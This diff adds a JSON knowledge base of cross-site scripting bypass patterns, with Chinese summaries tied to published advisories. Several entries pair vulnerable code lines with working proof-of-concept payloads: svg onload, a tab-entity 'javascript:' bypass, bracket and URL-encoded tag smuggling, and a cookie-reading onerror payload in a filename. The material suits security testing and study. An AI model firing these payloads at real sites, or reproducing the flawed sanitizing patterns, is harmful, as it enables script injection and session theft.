@@ -1,0 +1,291 @@
+[
+  {
+    "id": "XSS-KB-0006",
+    "summary": "数据库错误包含请求值并经 Twig 的 raw 过滤器输出时，可让输入触发类型错误，同时携带 HTML 事件标签。",
+    "tags": [
+      "数据库错误",
+      "Twig",
+      "raw",
+      "事件处理器"
+    ],
+    "trigger_conditions": [
+      "<div>{{ item.message | raw }}</div>"
+    ],
+    "example_code": "<svg onload=alert(document.domain)>",
+    "sources": [
+      "https://github.com/NeoRazorX/facturascripts/security/advisories/GHSA-g6w2-q45f-xrp4",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-23476"
+    ]
+  },
+  {
+    "id": "XSS-KB-0007",
+    "summary": "SVG 清理器只检查静态属性且未阻止 animate 元素时，可利用动画在渲染阶段把链接属性改为脚本协议。",
+    "tags": [
+      "SVG",
+      "animate",
+      "运行时属性变更",
+      "javascript协议"
+    ],
+    "trigger_conditions": [
+      "if tag == \"script\" || tag == \"iframe\" || tag == \"object\" || tag == \"embed\" || tag == \"foreignobject\" {",
+      "if strings.HasPrefix(key, \"on\") {"
+    ],
+    "example_code": "<animate attributeName=\"href\" values=\"javascript:alert(document.domain)\" begin=\"0s\" fill=\"freeze\"/>",
+    "sources": [
+      "https://github.com/siyuan-note/siyuan/security/advisories/GHSA-5hc8-qmg8-pw27",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-31807"
+    ]
+  },
+  {
+    "id": "XSS-KB-0008",
+    "summary": "过滤器按 javascript: 字面前缀拦截 URL，但浏览器会移除协议内部制表符或换行符时，可用字符实体插入这些控制字符。",
+    "tags": [
+      "URL协议",
+      "字符实体",
+      "控制字符",
+      "前缀校验"
+    ],
+    "trigger_conditions": [
+      "val := strings.TrimSpace(strings.ToLower(a.Val))",
+      "if strings.HasPrefix(val, \"javascript:\") {"
+    ],
+    "example_code": "<a href=\"java&#9;script:alert(document.domain)\">",
+    "sources": [
+      "https://github.com/siyuan-note/siyuan/security/advisories/GHSA-pmc9-f5qr-2pcr",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-31809"
+    ]
+  },
+  {
+    "id": "XSS-KB-0009",
+    "summary": "输入先经 htmlspecialchars() 再把方括号转换为尖括号时，可用方括号形式的标签穿过编码步骤。",
+    "tags": [
+      "PHP",
+      "htmlspecialchars",
+      "后置转换",
+      "方括号"
+    ],
+    "trigger_conditions": [
+      "$messageText = $gL10n->get($messageId, array(htmlspecialchars($messageVar1)));",
+      "$text = strtr($text, '[]', '<>');"
+    ],
+    "example_code": "[script]alert(document.domain)[/script]",
+    "sources": [
+      "https://github.com/Admidio/admidio/security/advisories/GHSA-gq27-fc8w-vcmp",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-41661"
+    ]
+  },
+  {
+    "id": "XSS-KB-0010",
+    "summary": "输入经 json_encode() 传入前端后又被写入 innerHTML 时，可用 HTML 事件标签测试二次解析；JSON 字符串编码不等于 HTML 输出编码。",
+    "tags": [
+      "PHP",
+      "JSON编码",
+      "innerHTML",
+      "二次解析"
+    ],
+    "trigger_conditions": [
+      "echo 'avideoAlertInfo(' . json_encode($_REQUEST['404ErrorMsg']) . ');';",
+      "span.innerHTML = msg;"
+    ],
+    "example_code": "<img src=x onerror=alert(document.domain)>",
+    "sources": [
+      "https://github.com/WWBN/AVideo/security/advisories/GHSA-wfq5-qgqp-hvhv",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-33035"
+    ]
+  },
+  {
+    "id": "XSS-KB-0011",
+    "summary": "仅当查询恰好返回一条记录时才直接回显搜索词的分支，需要让 payload 与有效搜索词同时出现以进入漏洞分支。",
+    "tags": [
+      "PHP",
+      "条件分支",
+      "搜索结果",
+      "HTML正文"
+    ],
+    "trigger_conditions": [
+      "count($this->_category_products)==1",
+      "$GLOBALS['gui']->setNotify(sprintf($GLOBALS['language']->catalogue['notify_product_search_one'], $_REQUEST['search']['keywords']));"
+    ],
+    "example_code": "SAMSUNG <script>alert(\"Test!\")</script>",
+    "sources": [
+      "https://github.com/cubecart/v6/security/advisories/GHSA-gvcp-wpvp-c6f7",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-44376"
+    ]
+  },
+  {
+    "id": "XSS-KB-0012",
+    "summary": "先执行标签过滤和 HTML 编码、随后又 urldecode() 的路径，可用 URL 编码的标签在最后一次解码后重现可执行 HTML。",
+    "tags": [
+      "PHP",
+      "后置URL解码",
+      "HTML编码",
+      "标签过滤"
+    ],
+    "trigger_conditions": [
+      "urldecode( serendipity_specialchars( strip_tags( implode(' ', $search) ) ) )"
+    ],
+    "example_code": "zz%3Csvg/onload%3Dalert%601%60%3Ezz",
+    "sources": [
+      "https://github.com/s9y/Serendipity/security/advisories/GHSA-6c2x-mjmq-vx4q",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-73628"
+    ]
+  },
+  {
+    "id": "XSS-KB-0013",
+    "summary": "Markdown 代码围栏的 info-string 被原样写进双引号 class 属性时，可在 info-string 中闭合属性并插入 HTML 标签。",
+    "tags": [
+      "Markdown",
+      "HTML属性",
+      "info-string",
+      "引号闭合"
+    ],
+    "trigger_conditions": [],
+    "example_code": "rust highlight_lines=1 highlight_lines_class='\"><script>alert(1)</script>'",
+    "sources": [
+      "https://github.com/leandrocp/mdex_native/security/advisories/GHSA-v664-pmxr-mxxx",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-53427"
+    ]
+  },
+  {
+    "id": "XSS-KB-0015",
+    "summary": "Cookie 或 Authorization 中的值被直接拼进单引号 JavaScript 字符串时，应针对字符串边界设计 payload，并保留脚本响应的执行前提。",
+    "tags": [
+      "Cookie",
+      "Authorization",
+      "JavaScript字符串",
+      "引号闭合"
+    ],
+    "trigger_conditions": [
+      "[\"set_token_auth('\", Token, \"');\"]"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://github.com/rabbitmq/rabbitmq-server/security/advisories/GHSA-2rf7-f6r6-8rwh",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-67237"
+    ]
+  },
+  {
+    "id": "XSS-KB-0017",
+    "summary": "分页组件用 parse_str() 解析查询串，再用 build_query() 重组 URL。查询值在重组后仍处于已解码状态，分页 URL 随后写入带引号的 HTML 数据属性。该机制适用于从当前请求生成分页链接并替换现有组件标记的场景。URL 序列化与最终属性编码是两个独立的处理边界。",
+    "tags": [
+      "parse_str",
+      "build_query",
+      "URL解码",
+      "查询串重组",
+      "分页链接",
+      "HTML数据属性",
+      "缺少属性转义"
+    ],
+    "trigger_conditions": [
+      "parse_str( $pieces['query'], $query );",
+      "$ret = build_query($qs);"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/7f0f453c-ca01-4ccc-b8c0-4468db40386a?source=cve",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-87869",
+      "https://plugins.trac.wordpress.org/browser/filter-everything/tags/1.9.6/src/UrlManager.php#L208",
+      "https://plugins.trac.wordpress.org/browser/filter-everything/tags/1.9.6/src/wpc-helpers.php#L207",
+      "https://plugins.trac.wordpress.org/browser/filter-everything/tags/1.9.6/src/wpc-third-party.php#L793"
+    ]
+  },
+  {
+    "id": "XSS-KB-0018",
+    "summary": "经过 JSON 反序列化的值与预期 HMAC 进行 PHP 宽松比较时，类型转换破坏了响应分支所依赖的签名校验。该分支又直接拼接自检文本生成 HTML 响应。此机制适用于签名保护的诊断或自检输出，签名校验的类型约束和响应正文的上下文编码都需要独立成立。",
+    "tags": [
+      "JSON反序列化",
+      "PHP宽松比较",
+      "HMAC校验",
+      "类型转换",
+      "自检响应",
+      "HTML正文",
+      "缺少输出转义"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/5aeea62b-bd6c-4fe2-8c0f-8c9919688e87?source=cve",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-17532",
+      "https://plugins.trac.wordpress.org/browser/seraphinite-accelerator/tags/2.29.18/common.php#L6036",
+      "https://plugins.trac.wordpress.org/browser/seraphinite-accelerator/tags/2.29.18/cache_ex.php#L838",
+      "https://plugins.trac.wordpress.org/browser/seraphinite-accelerator/tags/2.29.19/common.php#L6036"
+    ]
+  },
+  {
+    "id": "XSS-KB-0019",
+    "summary": "错误消息构造先用 sanitize_text_field() 净化编码态输入，之后才执行 Base64 解码，解码结果随诊断消息进入 HTML 正文。该机制适用于以编码文本传递诊断参数的场景。净化发生时，原始文本尚不可见，最终 HTML 输出边界仍需对解码后的值编码。",
+    "tags": [
+      "sanitize_text_field",
+      "base64_decode",
+      "先净化后解码",
+      "错误消息",
+      "HTML正文",
+      "缺少输出转义"
+    ],
+    "trigger_conditions": [
+      "base64_decode(sanitize_text_field($_REQUEST['uri']))"
+    ],
+    "example_code": "",
+    "sources": [
+      "https://www.wordfence.com/threat-intel/vulnerabilities/id/20816039-0b1c-420a-b5f4-b5370d0331da?source=cve",
+      "https://cveawg.mitre.org/api/cve/CVE-2026-17577",
+      "https://plugins.trac.wordpress.org/browser/ssl-zen/tags/4.7.42/ssl_zen/classes/class.ssl_zen_messages.php#L44",
+      "https://plugins.trac.wordpress.org/browser/ssl-zen/tags/4.7.42/ssl_zen/classes/class.ssl_zen_admin.php#L863",
+      "https://plugins.trac.wordpress.org/browser/ssl-zen/tags/4.7.43/ssl_zen/classes/class.ssl_zen_messages.php#L44"
+    ]
+  },
+  {
+    "id": "XSS-KB-0026",
+    "summary": "React 组件在加载状态用 dangerouslySetInnerHTML 渲染未经净化的外部 prop，而非普通 JSX 文本绑定时，短暂的占位界面也会解析 HTML。适用于应用把 URL 参数传给组件 repo 等显示属性的场景；payload 应使用能在插入 HTML 时触发的事件标签，并在加载分支而非仅在成功结果中观察。库本身不保证存在可远程控制的输入，必须核对调用方传参。",
+    "tags": [
+      "React",
+      "dangerouslySetInnerHTML",
+      "加载状态分支",
+      "组件prop",
+      "调用方输入",
+      "事件属性"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-27612",
+      "https://github.com/denpiligrim/repostat/security/advisories/GHSA-fm8c-6m29-rp6j"
+    ]
+  },
+  {
+    "id": "XSS-KB-0027",
+    "summary": "上传确认界面将 File.name 等可控文件名拼进 innerHTML 而不按 HTML 文本编码时，文件名会变成标签而不是纯文本。适用于任何文件类型的本地上传预览或确认流程；payload 应放在文件名而不是文件内容中，保留扩展名并使用事件标签。需要用户实际上传该文件，效果限于该用户当前页面会话，不能据此推断存储型或跨用户传播。",
+    "tags": [
+      "文件名元数据",
+      "innerHTML",
+      "上传确认",
+      "本地用户交互",
+      "HTML事件标签",
+      "非文件内容"
+    ],
+    "trigger_conditions": [],
+    "example_code": "<img src=x onerror=alert(document.cookie)>.pdf",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-33436",
+      "https://github.com/Stirling-Tools/Stirling-PDF/security/advisories/GHSA-q5j3-4m5w-wp75"
+    ]
+  },
+  {
+    "id": "XSS-KB-0028",
+    "summary": "OIDC 回调错误处理把 error/error_description 查询值直接写入 innerHTML 时，认证失败页面会把不可信错误文本作为 HTML 执行。适用于登录重定向和重新认证分支；payload 应放在能进入错误分支的查询值中，使用 DOM 插入时触发的事件标签，不能只检查认证成功路径。应独立确认同源已有登录会话或 SharedWorker 是否使错误页执行具有更大影响。",
+    "tags": [
+      "OIDC回调",
+      "error_description",
+      "innerHTML",
+      "认证失败分支",
+      "HTML事件标签",
+      "同源会话"
+    ],
+    "trigger_conditions": [],
+    "example_code": "",
+    "sources": [
+      "https://cveawg.mitre.org/api/cve/CVE-2026-41200",
+      "https://github.com/NUWCDIVNPT/stig-manager/security/advisories/GHSA-wg33-j3rv-jq72"
+    ]
+  }
+]
